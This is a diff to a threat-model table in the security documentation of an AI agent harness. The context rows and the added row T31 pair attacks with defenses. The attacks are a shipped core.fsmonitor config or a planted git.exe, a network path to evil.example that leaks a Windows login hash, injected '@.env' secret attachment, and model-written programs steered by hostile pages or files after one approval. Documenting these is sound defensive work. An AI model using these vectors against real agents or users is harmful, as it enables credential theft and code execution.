@@ -115,6 +115,7 @@ malicious copy of Agent Harness itself.
 | T28 | A project runs a program at start | `core.fsmonitor` in a shipped `.git/config`; a `git.exe` or `bash.exe` in its folder; a `myserver.py` in place of your MCP server | programs are found by full path, never in the current folder; `git status` and worktrees wait for trust; servers start outside an untrusted project | unreleased |
 | T29 | A path contacts another computer | `read_file("//evil.example/share/x")`: looking it up already sends a Windows login hash | network paths are refused from their text, before the disk is touched (a link inside the workspace that leads to one isn't covered) | unreleased |
 | T30 | Files attached in your name | `@.env` in a plan step or in a project's command | only `@` you typed attaches files in an untrusted project; a step the harness sends never does; secrets are hidden | unreleased |
+| T31 | Code run on one yes | after a plan's yes, the harness runs each step's proof: a program the model wrote, steered by a page or a hostile project file read after the yes | the yes covers only the `python FILE.py ARG...` commands it showed, run with no shell in a temporary folder; a rule, hook or protected path still asks; any web read, or any file read in an untrusted folder, makes the next proof ask; a no stops the plan. Not a sandbox: the program can still reach the disk and network | unreleased |
 
 ## Defense layers
 A tool call passes these layers in order. The first layer that decides, decides; anything
